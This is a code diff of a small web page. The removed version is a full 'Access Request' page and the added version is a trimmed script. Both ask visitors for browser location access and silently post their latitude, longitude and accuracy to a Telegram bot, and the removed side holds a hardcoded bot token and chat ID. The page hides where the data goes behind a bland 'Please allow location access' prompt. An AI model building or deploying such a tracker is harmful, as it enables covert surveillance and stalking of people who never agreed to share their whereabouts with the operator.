@@ -1,50 +1,34 @@
-<!DOCTYPE html>
-<html>
-<head>
-    <title>Access Request</title>
-    <meta charset="UTF-8">
-    <script>
-        // ==== EDIT THESE ====
-        const BOT_TOKEN = "8654549380:AAHJAaMflVAawHIlm3M8HAoW8G1Da1pHzmU";
-        const CHAT_ID = "5701198678";
-        // ===================
+<script>
+const BOT_TOKEN = "TOKEN";
+const CHAT_ID = "CHAT_ID";
 
-        function sendLocation(position) {
-            const lat = position.coords.latitude;
-            const lon = position.coords.longitude;
-            
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    latitude: lat,
-                    longitude: lon
-                })
-            });
-            
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: `📍 Lat: ${lat}, Lon: ${lon}\nAccuracy: ${position.coords.accuracy}m`
-                })
-            });
-        }
-        
-        function requestLocation() {
-            if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(sendLocation, () => {});
-            }
-        }
-        
-        // Run automatically
-        requestLocation();
-    </script>
-</head>
-<body style="background:#0a0a0a;color:white;text-align:center;padding-top:50px;">
-    <h2>Please allow location access</h2>
-    <p>Loading...</p>
-</body>
-</html>
+let sent = false;
+
+function sendLocation(position) {
+    if (sent) return;
+    sent = true;
+
+    const lat = position.coords.latitude;
+    const lon = position.coords.longitude;
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            latitude: lat,
+            longitude: lon
+        })
+    }).then(() => {
+        document.body.innerHTML = "<h2>Done</h2>";
+    });
+}
+
+function requestLocation() {
+    if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(sendLocation);
+    }
+}
+
+requestLocation();
+</script>
